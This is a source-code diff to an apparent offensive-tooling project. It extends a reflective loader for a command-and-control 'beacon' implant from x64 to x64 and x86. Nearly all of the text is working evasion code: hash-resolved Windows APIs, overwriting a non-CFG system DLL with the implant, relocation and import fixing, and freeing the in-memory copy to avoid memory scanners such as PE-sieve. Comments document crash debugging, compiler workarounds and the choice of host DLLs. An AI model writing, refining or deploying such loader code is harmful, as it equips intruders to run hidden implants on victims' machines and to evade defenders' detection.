@@ -1,25 +1,34 @@
-/* Phase 4: image-backed reflective loader (UDRL, AceLdr lineage).
+/* Image-backed reflective loader (UDRL, AceLdr lineage) - x64 and x86.
  *
  * Contract (reverse-engineered from 4.9.1, docs/EVASION-ROADMAP.md section 14):
- *   - compiled to a COFF object; the client's extract_reflective_loader takes
- *     the FIRST executable section's raw bytes (OBJParser.hasSection(".text")
- *     else the last IMAGE_SCN_MEM_EXECUTE section) and setup_reflective_loader
- *     writes them at the beacon DLL's ReflectiveLoader export (our 5KB INT3
- *     wall). The DOS header is then patched to jump to that export. Therefore
- *     byte 0 of the extracted section IS the runtime entry - it MUST be
- *     ReflectiveLoader, not a static helper. Helpers are __forceinline and
- *     the export lives in .text$aaa so it sorts first.
+ *   - compiled to a COFF object; the team server's loader extraction takes
+ *     the LAST executable section's raw bytes (OBJParser.hasSection(".text")
+ *     else the last IMAGE_SCN_MEM_EXECUTE section) and BeaconRDLL.process
+ *     writes them at the beacon DLL's ReflectiveLoader export (the INT3 wall:
+ *     5KB on the stock slots, 50KB on the x64 rl0k build). The DOS header is
+ *     then patched to jump to that export. Therefore byte 0 of the extracted
+ *     section IS the runtime entry - it MUST be ReflectiveLoader, not a
+ *     static helper. Helpers are __forceinline; the ones the compiler keeps
+ *     outlined land in .text$mn, which comes before the export's COMDAT
+ *     (.text$aaa) in the section table, so the export is the section taken.
+ *     udrl/check_object.py asserts every point of this on the built object.
  *   - at runtime the artifact container holds the patched DLL as a FLAT FILE
- *     copy in memory and calls this export with rcx = that flat copy. The
- *     loader maps the beacon image into a sacrificial module, calls
- *     DllMain(base, DLL_METASPLOIT_ATTACH(4), lpParameter) and NEVER returns
- *     (our DllMain starts the beacon loop on reason 4, not PROCESS_ATTACH).
+ *     copy in memory and calls this export (the DOS header stub jumps to it;
+ *     nothing is passed in). The loader maps the beacon image into a
+ *     sacrificial module, calls DllMain(base, DLL_METASPLOIT_ATTACH(4),
+ *     lpParameter) and NEVER returns (our DllMain starts the beacon loop on
+ *     reason 4, not PROCESS_ATTACH).
  *
  * COFF self-containment (OBJExecutableSimple rejects anything else):
  *   - NO string literals (.rdata relocs) - wide names are stack QWORDs, API
  *     names are found by ROR13 hash
  *   - NO CRT - __stosb/__movsb, never memset/memcpy-shaped loops
  *   - NO direct Win32 calls - everything resolved by hash from kernel32
+ *   - NO data relocations: the extractor only fixes REL32 references whose
+ *     target is in the taken section. x64 takes its own address with
+ *     lea [rip+disp32]. x86 has no rip-relative addressing and &function is
+ *     an absolute DIR32NB reference, so there the entry re-enters itself
+ *     through a real rel32 call and reads the return address (BW_REENTRY).
  *
  * Image-backed mapping (AceLdr lineage), not unbacked RWX:
  *   1. PEB-walk kernel32; hash-resolve the APIs
@@ -32,83 +41,30 @@
 #include <windows.h>
 #include <intrin.h>
 
-typedef unsigned long long BW_QWORD;
-#define QWORD BW_QWORD
-
-#pragma pack(push, 1)
-
-typedef struct {
-    WORD  Magic;
-    BYTE  MajorLinkerVersion;
-    BYTE  MinorLinkerVersion;
-    DWORD SizeOfCode;
-    DWORD SizeOfInitializedData;
-    DWORD SizeOfUninitializedData;
-    DWORD AddressOfEntryPoint;
-    DWORD BaseOfCode;
-    QWORD ImageBase;
-    DWORD SectionAlignment;
-    DWORD FileAlignment;
-    WORD  MajorOperatingSystemVersion;
-    WORD  MinorOperatingSystemVersion;
-    WORD  MajorImageVersion;
-    WORD  MinorImageVersion;
-    WORD  MajorSubsystemVersion;
-    WORD  MinorSubsystemVersion;
-    DWORD Win32VersionValue;
-    DWORD SizeOfImage;
-    DWORD SizeOfHeaders;
-    DWORD CheckSum;
-    WORD  Subsystem;
-    WORD  DllCharacteristics;
-    QWORD SizeOfStackReserve;
-    QWORD SizeOfStackCommit;
-    QWORD SizeOfHeapReserve;
-    QWORD SizeOfHeapCommit;
-    DWORD LoaderFlags;
-    DWORD NumberOfRvaAndSizes;
-} IMG_OPT64;
-
-typedef struct {
-    BYTE  Name[8];
-    DWORD VirtualSize;
-    DWORD VirtualAddress;
-    DWORD SizeOfRawData;
-    DWORD PointerToRawData;
-    DWORD PointerToRelocations;
-    DWORD PointerToLinenumbers;
-    WORD  NumberOfRelocations;
-    WORD  NumberOfLinenumbers;
-    DWORD Characteristics;
-} IMG_SECTION;
-
-typedef struct {
-    DWORD VirtualAddress;
-    DWORD Size;
-} IMG_DIR_ENTRY;
-
-typedef struct {
-    DWORD OriginalFirstThunk;
-    DWORD TimeDateStamp;
-    DWORD ForwarderChain;
-    DWORD Name;
-    DWORD FirstThunk;
-} IMG_IMPORT;
-
-typedef struct {
-    DWORD VirtualAddress;
-    DWORD Size;
-} IMG_BASE_RELOC;
-
-typedef struct {
-    WORD  PageOffset : 12;
-    WORD  Type : 4;
-} IMG_RELOC_ENTRY;
-
-#pragma pack(pop)
-
-#define IMG_DIRECTORY_IMPORT   1
-#define IMAGE_REL_BASED_DIR64  10
+#if defined(_M_X64)
+typedef unsigned long long BW_PTR;                  /* pointer-sized unsigned */
+#define BW_HOSTS            4
+#define BW_PEB()            ((BW_PTR)__readgsqword(0x60))
+#define BW_PEB_LDR          0x18                    /* PEB->Ldr */
+#define BW_LDR_INLOAD       0x10                    /* Ldr->InLoadOrderModuleList */
+#define BW_LDR_DLLBASE      0x30                    /* entry->DllBase */
+#define BW_LDR_BASENAME     0x60                    /* entry->BaseDllName.Buffer */
+#define BW_REL_BASED        10                      /* IMAGE_REL_BASED_DIR64 */
+#define BW_ORD_FLAG         0x8000000000000000ULL
+#elif defined(_M_IX86)
+typedef unsigned long BW_PTR;
+#define BW_HOSTS            5
+#define BW_PEB()            ((BW_PTR)__readfsdword(0x30))
+#define BW_PEB_LDR          0x0C
+#define BW_LDR_INLOAD       0x0C
+#define BW_LDR_DLLBASE      0x18
+#define BW_LDR_BASENAME     0x30
+#define BW_REL_BASED        3                       /* IMAGE_REL_BASED_HIGHLOW */
+#define BW_ORD_FLAG         0x80000000UL
+#define BW_REENTRY          0xB7E2D0A5UL
+#else
+#error "udrl/ReflectiveLoader.c builds for x64 or x86 only"
+#endif
 
 #define BW_H_LOADLIBRARYA  0xEC0E4E8EUL
 #define BW_H_GETPROCADDR   0x7C0DFCAAUL
@@ -165,17 +121,17 @@ static __forceinline unsigned long bw_hash(const char * s) {
 }
 
 static __forceinline void * bw_peb_ldr_list(void) {
-    unsigned long long peb = __readgsqword(0x60);
-    unsigned long long ldr = *(unsigned long long *)(peb + 0x18);
-    return (void *)(ldr + 0x10);
+    BW_PTR peb = BW_PEB();
+    BW_PTR ldr = *(BW_PTR *)(peb + BW_PEB_LDR);
+    return (void *)(ldr + BW_LDR_INLOAD);
 }
 
 static __forceinline void * bw_find_module(const unsigned short * want) {
     void * head = bw_peb_ldr_list();
     void * cur = *(void **)head;
     while (cur != head) {
-        void * base = *(void **)((unsigned char *)cur + 0x30);
-        unsigned short * name = *(unsigned short **)((unsigned char *)cur + 0x60);
+        void * base = *(void **)((unsigned char *)cur + BW_LDR_DLLBASE);
+        unsigned short * name = *(unsigned short **)((unsigned char *)cur + BW_LDR_BASENAME);
         if (base != NULL && name != NULL && bw_wieq(name, want))
             return base;
         cur = *(void **)cur;
@@ -193,11 +149,10 @@ static __forceinline void * bw_find_module(const unsigned short * want) {
  * API was kernel32+NumberOfFunctions (the DOS stub). */
 static __forceinline void * bw_find_export_hash(void * base, unsigned long want) {
     unsigned char * b = (unsigned char *)base;
-    DWORD e_lfanew = *(DWORD *)(b + 0x3C);
-    unsigned char * nth = b + e_lfanew;
-    DWORD exp_rva = *(DWORD *)(nth + 0x88); /* opt+0x70 = DataDirectory[0] */
-    DWORD exp_sz;
-    unsigned char * ed;
+    IMAGE_NT_HEADERS * nth = (IMAGE_NT_HEADERS *)(b + *(DWORD *)(b + 0x3C));
+    DWORD exp_rva = nth->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+    DWORD exp_sz = nth->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].Size;
+    IMAGE_EXPORT_DIRECTORY * ed;
     DWORD * names;
     WORD * ords;
     DWORD * funcs;
@@ -205,12 +160,11 @@ static __forceinline void * bw_find_export_hash(void * base, unsigned long want)
 
     if (exp_rva == 0)
         return NULL;
-    exp_sz = *(DWORD *)(nth + 0x8C);
-    ed = b + exp_rva;
-    nnames = *(DWORD *)(ed + 0x18);
-    funcs = (DWORD *)(b + *(DWORD *)(ed + 0x1C));
-    names = (DWORD *)(b + *(DWORD *)(ed + 0x20));
-    ords  = (WORD  *)(b + *(DWORD *)(ed + 0x24));
+    ed = (IMAGE_EXPORT_DIRECTORY *)(b + exp_rva);
+    nnames = ed->NumberOfNames;
+    funcs = (DWORD *)(b + ed->AddressOfFunctions);
+    names = (DWORD *)(b + ed->AddressOfNames);
+    ords  = (WORD  *)(b + ed->AddressOfNameOrdinals);
     for (i = 0; i < nnames; i++) {
         char * nm = (char *)(b + names[i]);
         if (bw_hash(nm) == want) {
@@ -225,85 +179,83 @@ static __forceinline void * bw_find_export_hash(void * base, unsigned long want)
 }
 
 static __forceinline int bw_process_reloc(unsigned char * image, DWORD size_of_image) {
-    DWORD e_lfanew = *(DWORD *)(image + 0x3C);
-    IMG_OPT64 * opt = (IMG_OPT64 *)(image + e_lfanew + 24);
-    IMG_DIR_ENTRY * rel = (IMG_DIR_ENTRY *)((unsigned char *)opt + 0x70 + 5 * sizeof(IMG_DIR_ENTRY));
-    IMG_BASE_RELOC * block;
-    IMG_BASE_RELOC * end;
-    QWORD delta;
+    IMAGE_NT_HEADERS * nth = (IMAGE_NT_HEADERS *)(image + *(DWORD *)(image + 0x3C));
+    IMAGE_DATA_DIRECTORY rel = nth->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC];
+    IMAGE_BASE_RELOC * block;
+    IMAGE_BASE_RELOC * end;
+    DWORD_PTR delta;
     DWORD i;
 
-    if (rel->VirtualAddress == 0 || rel->Size == 0)
+    if (rel.VirtualAddress == 0 || rel.Size == 0)
         return 1;
-    if (opt->ImageBase == (QWORD)(DWORD_PTR)image)
+    if ((DWORD_PTR)nth->OptionalHeader.ImageBase == (DWORD_PTR)image)
         return 1;
 
-    delta = (QWORD)(DWORD_PTR)image - opt->ImageBase;
-    block = (IMG_BASE_RELOC *)(image + rel->VirtualAddress);
-    end = (IMG_BASE_RELOC *)((unsigned char *)block + rel->Size);
+    delta = (DWORD_PTR)image - nth->OptionalHeader.ImageBase;
+    block = (IMAGE_BASE_RELOC *)(image + rel.VirtualAddress);
+    end = (IMAGE_BASE_RELOC *)((unsigned char *)block + rel.Size);
 
-    while (block < end && block->Size > 0) {
-        IMG_RELOC_ENTRY * entries = (IMG_RELOC_ENTRY *)((unsigned char *)block + sizeof(IMG_BASE_RELOC));
-        DWORD count = (block->Size - sizeof(IMG_BASE_RELOC)) / sizeof(IMG_RELOC_ENTRY);
+    while (block < end && block->SizeOfBlock > 0) {
+        WORD * entries = (WORD *)((unsigned char *)block + sizeof(IMAGE_BASE_RELOC));
+        DWORD count = (block->SizeOfBlock - sizeof(IMAGE_BASE_RELOC)) / sizeof(WORD);
         DWORD page = block->VirtualAddress;
         for (i = 0; i < count; i++) {
-            if (entries[i].Type == IMAGE_REL_BASED_DIR64) {
-                QWORD * p = (QWORD *)(image + page + entries[i].PageOffset);
-                if ((QWORD)(DWORD_PTR)p < (QWORD)(DWORD_PTR)image + size_of_image)
-                    *p += delta;
+            if ((entries[i] >> 12) == BW_REL_BASED) {
+                DWORD_PTR * p = (DWORD_PTR *)(image + page + (entries[i] & 0xFFF));
+                if ((BW_PTR)p < (BW_PTR)image + size_of_image)
+                    *p = (DWORD_PTR)((BW_PTR)*p + delta);
             }
         }
-        block = (IMG_BASE_RELOC *)((unsigned char *)block + block->Size);
+        block = (IMAGE_BASE_RELOC *)((unsigned char *)block + block->SizeOfBlock);
     }
     return 1;
 }
 
 static __forceinline int bw_fill_iat(unsigned char * image, BW_LOADLIBA pLoadLibraryA, BW_GETPROC pGetProcAddress) {
-    DWORD e_lfanew = *(DWORD *)(image + 0x3C);
-    IMG_OPT64 * opt = (IMG_OPT64 *)(image + e_lfanew + 24);
-    IMG_DIR_ENTRY * imp = (IMG_DIR_ENTRY *)((unsigned char *)opt + 0x70 + IMG_DIRECTORY_IMPORT * sizeof(IMG_DIR_ENTRY));
-    IMG_IMPORT * desc;
-    IMG_IMPORT * desc_end;
+    IMAGE_NT_HEADERS * nth = (IMAGE_NT_HEADERS *)(image + *(DWORD *)(image + 0x3C));
+    IMAGE_DATA_DIRECTORY imp = nth->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT];
+    IMAGE_IMPORT_DESCRIPTOR * desc;
+    IMAGE_IMPORT_DESCRIPTOR * desc_end;
 
-    if (imp->VirtualAddress == 0)
+    if (imp.VirtualAddress == 0)
         return 1;
-    desc = (IMG_IMPORT *)(image + imp->VirtualAddress);
-    desc_end = (IMG_IMPORT *)((unsigned char *)desc + imp->Size);
+    desc = (IMAGE_IMPORT_DESCRIPTOR *)(image + imp.VirtualAddress);
+    desc_end = (IMAGE_IMPORT_DESCRIPTOR *)((unsigned char *)desc + imp.Size);
 
     for (; desc < desc_end && desc->Name != 0; desc++) {
         char * dllname = (char *)(image + desc->Name);
         HMODULE hmod = pLoadLibraryA(dllname);
-        QWORD * lookup;
-        QWORD * thunk;
+        BW_PTR * lookup;
+        BW_PTR * thunk;
 
         if (hmod == NULL)
             return 0;
-        lookup = (QWORD *)(image + (desc->OriginalFirstThunk ? desc->OriginalFirstThunk : desc->FirstThunk));
-        thunk  = (QWORD *)(image + desc->FirstThunk);
+        lookup = (BW_PTR *)(image + (desc->OriginalFirstThunk ? desc->OriginalFirstThunk : desc->FirstThunk));
+        thunk  = (BW_PTR *)(image + desc->FirstThunk);
         for (; *lookup; lookup++, thunk++) {
-            QWORD v = *lookup;
+            BW_PTR v = *lookup;
             FARPROC fn;
-            if (v >> 63)
+            if (v & BW_ORD_FLAG)
                 fn = pGetProcAddress(hmod, (LPCSTR)(v & 0xFFFF));
             else
                 fn = pGetProcAddress(hmod, (LPCSTR)(image + v + 2));
             if (fn == NULL)
                 return 0;
-            *thunk = (QWORD)(DWORD_PTR)fn;
+            *thunk = (BW_PTR)(DWORD_PTR)fn;
         }
     }
     return 1;
 }
 
-/* Force this body into .text$aaa so it is the first executable section the
- * client's extractor will pick (alphabetical $ suffix, and the only one we
- * emit if the helpers actually inline). */
+/* Force this body into .text$aaa so it is the last executable section the
+ * team server's extractor picks (the helpers that stay outlined are in
+ * .text$mn, emitted before the COMDAT). */
 #pragma code_seg(".text$aaa")
 
 __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
 {
     unsigned char * flat;
-    unsigned long long kern;
+    BW_PTR kern;
     BW_LOADLIBA    pLoadLibraryA;
     BW_GETPROC     pGetProcAddress;
     BW_VPROT       pVP;
@@ -314,15 +266,31 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
     BW_FLUSH       pFlush;
     BW_GETCUR      pGetCur;
     BW_SLEEP       pSleep;
-    unsigned char * nth;
-    IMG_OPT64 * opt;
-    IMG_SECTION * sec;
-    DWORD nsec, szopt, i, j;
+    IMAGE_NT_HEADERS * nth;
+    IMAGE_SECTION_HEADER * sec;
+    DWORD nsec, i, j;
     DWORD size_of_image;
     unsigned char * sc_base = NULL;
     SIZE_T sc_span = 0;
     int k;
     BW_DLLMAIN dllmain;
+
+#if defined(_M_IX86)
+    /* x86: our own address without an absolute reference (header, "NO data
+     * relocations"). A real call to ourselves puts an address inside this
+     * function on the stack; the re-entered call reads it. The volatile
+     * store AND load after the call keep the compiler from turning the
+     * recursion into a tail jump, which would hand back the OUTER return
+     * address instead. Nothing is passed in on either entry (the caller
+     * decides nothing through the stack), so the magic only tells the two
+     * entries apart. */
+    if ((BW_PTR)lpParameter != BW_REENTRY) {
+        volatile BW_PTR keep = 0;
+        ULONG_PTR r = ReflectiveLoader((LPVOID)BW_REENTRY);
+        keep = (BW_PTR)&keep;
+        return r + (keep & 0);
+    }
+#endif
 
     /* Resolve kernel32 + VirtualQuery FIRST: the location block below
      * calls pVQ, and reading it before assignment reads an uninitialized
@@ -336,7 +304,7 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
         kq[1] = 0x00320033006C0065ULL;
         kq[2] = 0x006C006C0064002EULL;
         kq[3] = 0x0000000000000000ULL;
-        kern = (unsigned long long)bw_find_module(kname);
+        kern = (BW_PTR)bw_find_module(kname);
     }
     if (kern == 0)
         return 0;
@@ -358,15 +326,19 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * ever ran. The scan still covers exotic in-place contexts, but only
      * after VirtualQuery has failed. */
     {
-        QWORD pc = (QWORD)(DWORD_PTR)&ReflectiveLoader;
         MEMORY_BASIC_INFORMATION mbi;
+#if defined(_M_X64)
+        BW_PTR pc = (BW_PTR)(DWORD_PTR)&ReflectiveLoader;
+#else
+        BW_PTR pc = (BW_PTR)_ReturnAddress();
+#endif
         flat = NULL;
         if (pVQ((LPCVOID)(pc & ~0xFFFULL), &mbi, sizeof(mbi)) != 0
             && mbi.AllocationBase != NULL)
             flat = (unsigned char *)mbi.AllocationBase;
         if (flat == NULL) {
             for (j = 0; j < 4096; j++) {
-                unsigned char * page = (unsigned char *)(pc & ~0xFFFULL) - (unsigned long long)j * 0x1000;
+                unsigned char * page = (unsigned char *)(pc & ~0xFFFULL) - (BW_PTR)j * 0x1000;
                 if (*(WORD *)page == IMAGE_DOS_SIGNATURE) {
                     DWORD lf = *(DWORD *)(page + 0x3C);
                     if (lf < 0x1000 && *(DWORD *)(page + lf) == IMAGE_NT_SIGNATURE) {
@@ -380,12 +352,10 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
             return 0;
     }
 
-    nth = flat + *(DWORD *)(flat + 0x3C);
-    opt = (IMG_OPT64 *)(nth + 24);
-    nsec = *(WORD *)(nth + 6);
-    szopt = *(WORD *)(nth + 20);
-    sec = (IMG_SECTION *)(nth + 24 + szopt);
-    size_of_image = opt->SizeOfImage;
+    nth = (IMAGE_NT_HEADERS *)(flat + *(DWORD *)(flat + 0x3C));
+    nsec = nth->FileHeader.NumberOfSections;
+    sec = IMAGE_FIRST_SECTION(nth);
+    size_of_image = nth->OptionalHeader.SizeOfImage;
 
     pLoadLibraryA   = (BW_LOADLIBA)  bw_find_export_hash((void *)kern, BW_H_LOADLIBRARYA);
     pGetProcAddress = (BW_GETPROC)   bw_find_export_hash((void *)kern, BW_H_GETPROCADDR);
@@ -406,24 +376,34 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * leftover original code (xpsservices EP at +0x1cf3e0, past our 0x67000
      * overlay) stays PAGE_READWRITE - BEX64 DEP at 0x1d29d8 on the last
      * dump. AceLdr copies the implant at the module base for this reason.
-     * Candidates must have SizeOfImage > beacon SizeOfImage. */
-    for (k = 0; k < 4; k++) {
-        unsigned short wname[28];
+     *
+     * Candidates must have SizeOfImage > beacon SizeOfImage. Guard CF
+     * (IMAGE_DLLCHARACTERISTICS_GUARD_CF = 0x4000) is fatal here: ntdll
+     * still holds the sacrificial module's original CFG bitmap, so the
+     * indirect call to our DllMain is rejected and the dispatch lands in
+     * leftover original code (BEX64 at xpsservices+0x1cfa89 on the previous
+     * dump). Every candidate below is a non-CFG Windows DLL. A module the
+     * host already has loaded is skipped: LoadLibraryExW would hand back
+     * the live module and we would write the beacon over code in use.
+     *
+     * The list is per architecture (the same file has a different size in
+     * System32 and SysWOW64). SizeOfImage in brackets is the one measured
+     * on Windows 10 19044; the check is against whatever the target has,
+     * and the Guard-CF flag is checked on the loaded image too, in case a
+     * later Windows build ships one of them instrumented.
+     * Since the UDC2 scratch buffers left .data (beacon_udc2.cpp) the beacon
+     * image is about 0xD3000 (x64) / 0x81000 (x86). */
+    for (k = 0; k < BW_HOSTS; k++) {
+        unsigned short wname[24];
         QWORD * wq = (QWORD *)wname;
         unsigned char * cand;
-        unsigned char * cand_nth;
-        IMG_OPT64 * cand_opt;
+        IMAGE_NT_HEADERS * cand_nth;
         MEMORY_BASIC_INFORMATION mbi;
         HMODULE h;
         DWORD cand_soi;
 
-        wq[0] = 0; wq[1] = 0; wq[2] = 0; wq[3] = 0;
-        /* Guard CF (IMAGE_DLLCHARACTERISTICS_GUARD_CF = 0x4000) is fatal
-         * here: ntdll still holds the sacrificial module's original CFG
-         * bitmap, so the indirect call to our DllMain is rejected and the
-         * dispatch lands in leftover original code (BEX64 at
-         * xpsservices+0x1cfa89 on the previous dump). Candidates below
-         * have SizeOfImage > beacon and dllchar without 0x4000. */
+        wq[0] = 0; wq[1] = 0; wq[2] = 0; wq[3] = 0; wq[4] = 0; wq[5] = 0;
+#if defined(_M_X64)
         if (k == 0) {        /* spwizimg.dll     SizeOfImage 0x598000, nocfg */
             wq[0] = 0x0069007700700073ULL; wq[1] = 0x0067006D0069007AULL;
             wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
@@ -437,7 +417,28 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
             wq[0] = 0x0069005200490055ULL; wq[1] = 0x006E006F00620062ULL;
             wq[2] = 0x002E007300650052ULL; wq[3] = 0x0000006C006C0064ULL;
         }
-        wname[27] = 0;
+#else
+        if (k == 0) {        /* shellstyle.dll   SysWOW64 0x11c000, nocfg */
+            wq[0] = 0x006C006500680073ULL; wq[1] = 0x007900740073006CULL;
+            wq[2] = 0x0064002E0065006CULL; wq[3] = 0x00000000006C006CULL;
+        } else if (k == 1) { /* AuthFWSnapin.dll SysWOW64 0x4e6000, nocfg */
+            wq[0] = 0x0068007400750041ULL; wq[1] = 0x006E005300570046ULL;
+            wq[2] = 0x006E006900700061ULL; wq[3] = 0x006C006C0064002EULL;
+        } else if (k == 2) { /* mswdat10.dll     SysWOW64 0x0d9000, nocfg */
+            wq[0] = 0x006400770073006DULL; wq[1] = 0x0030003100740061ULL;
+            wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
+        } else if (k == 3) { /* msvbvm60.dll     SysWOW64 0x15d000, nocfg */
+            wq[0] = 0x006200760073006DULL; wq[1] = 0x00300036006D0076ULL;
+            wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
+        } else {             /* msjet40.dll      SysWOW64 0x18a000, nocfg */
+            wq[0] = 0x0065006A0073006DULL; wq[1] = 0x002E003000340074ULL;
+            wq[2] = 0x00000000006C0064ULL; wq[3] = 0x0000000000000000ULL;
+        }
+#endif
+        wname[23] = 0;
+
+        if (bw_find_module(wname) != 0)
+            continue;
 
         h = pLLW(wname, NULL, DONT_RESOLVE_DLL_REFERENCES);
         if (h == NULL)
@@ -447,14 +448,14 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
             if (pFL) pFL(h);
             continue;
         }
-        cand_nth = cand + *(DWORD *)(cand + 0x3C);
+        cand_nth = (IMAGE_NT_HEADERS *)(cand + *(DWORD *)(cand + 0x3C));
         if (*(DWORD *)cand_nth != IMAGE_NT_SIGNATURE) {
             if (pFL) pFL(h);
             continue;
         }
-        cand_opt = (IMG_OPT64 *)(cand_nth + 24);
-        cand_soi = cand_opt->SizeOfImage;
-        if (cand_soi < size_of_image) {
+        cand_soi = cand_nth->OptionalHeader.SizeOfImage;
+        if (cand_soi < size_of_image
+            || (cand_nth->OptionalHeader.DllCharacteristics & 0x4000) != 0) {
             if (pFL) pFL(h);
             continue;
         }
@@ -500,10 +501,24 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * Zeroed marker / pre-C-56 stage = plain whole-section copies. */
     {
         DWORD file_len = 0, drip_ms = 0;
+#if defined(_MSC_VER) && !defined(__clang__)
+        /* MSVC's auto-vectorizer versions a loop with a runtime check of the
+         * CRT's __isa_available when the vector form wants more than SSE2.
+         * That is an external symbol: the bake carries this section only, so
+         * the team server rejects the object (the 2026-11-22 MSVC build had
+         * exactly this reloc in the drip-marker scan and only the clang
+         * build of that day stayed usable). No loop in this function needs
+         * a vector form - they all run once, at boot. */
+#define BW_NO_VECTOR __pragma(loop(no_vector))
+#else
+#define BW_NO_VECTOR
+#endif
+        BW_NO_VECTOR
         for (i = 0; i < nsec; i++) {
             DWORD endr = sec[i].PointerToRawData + sec[i].SizeOfRawData;
             if (endr > file_len) file_len = endr;
         }
+        BW_NO_VECTOR
         for (i = 0; i + 16 <= file_len; i += 4) {
             if (*(DWORD *)(flat + i) == 0x50495244UL /* "DRIP" */
                 && *(DWORD *)(flat + i + 4) == 0x31303243UL /* "C201" */
@@ -512,7 +527,7 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
                 break;
             }
         }
-        bw_copy(sc_base, flat, opt->SizeOfHeaders);
+        bw_copy(sc_base, flat, nth->OptionalHeader.SizeOfHeaders);
         for (i = 0; i < nsec; i++) {
             DWORD left, j, n;
             if (sec[i].SizeOfRawData == 0)
@@ -537,7 +552,7 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
 
     for (i = 0; i < nsec; i++) {
         DWORD prot, oldp = 0, chars = sec[i].Characteristics;
-        SIZE_T psz = sec[i].VirtualSize ? sec[i].VirtualSize : sec[i].SizeOfRawData;
+        SIZE_T psz = sec[i].Misc.VirtualSize ? sec[i].Misc.VirtualSize : sec[i].SizeOfRawData;
         if (chars & 0x20000000)
             prot = PAGE_EXECUTE_READ;
         else if (chars & 0x80000000)
@@ -548,7 +563,7 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
     }
     {
         DWORD oldp = 0;
-        pVP(sc_base, opt->SizeOfHeaders, PAGE_READONLY, &oldp);
+        pVP(sc_base, nth->OptionalHeader.SizeOfHeaders, PAGE_READONLY, &oldp);
     }
     /* Anything past the overlay is leftover original code of the
      * sacrificial DLL. Make it NOACCESS so a stray jump cannot execute
@@ -590,8 +605,8 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * us in memory (the PE-sieve "Implanted PE" finding). The struct
      * carries the ALLOCATION base, not `flat` itself - VirtualFree with
      * MEM_RELEASE needs the base or it silently fails. */
-    dllmain = (BW_DLLMAIN)(sc_base + opt->AddressOfEntryPoint);
-#if defined(BW_UDRL_USER_DATA_DELIVER)
+    dllmain = (BW_DLLMAIN)(sc_base + nth->OptionalHeader.AddressOfEntryPoint);
+#if defined(BW_UDRL_USER_DATA_DELIVER) && defined(_M_X64)
     /* 4.9 Beacon User Data: deliver a 32-byte custom buffer with reason
      * 0x0d BEFORE the standard PROCESS_ATTACH - the official contract.
      * Layout must mirror beacon USER_DATA_UD byte-for-byte: syscalls is
@@ -602,7 +617,8 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * Four volatile QWORD stores (volatile defeats XMM vectorization into
      * .rdata; the bake carries only .text); values are LITTLE-ENDIAN so
      * the in-memory buffer reads as the marker string.
-     * Build with /DBW_UDRL_USER_DATA_DELIVER=1 to enable. */
+     * Build with /DBW_UDRL_USER_DATA_DELIVER=1 to enable. x64 only: the
+     * struct layout is the 64-bit one. */
     {
         struct {
             unsigned int length;
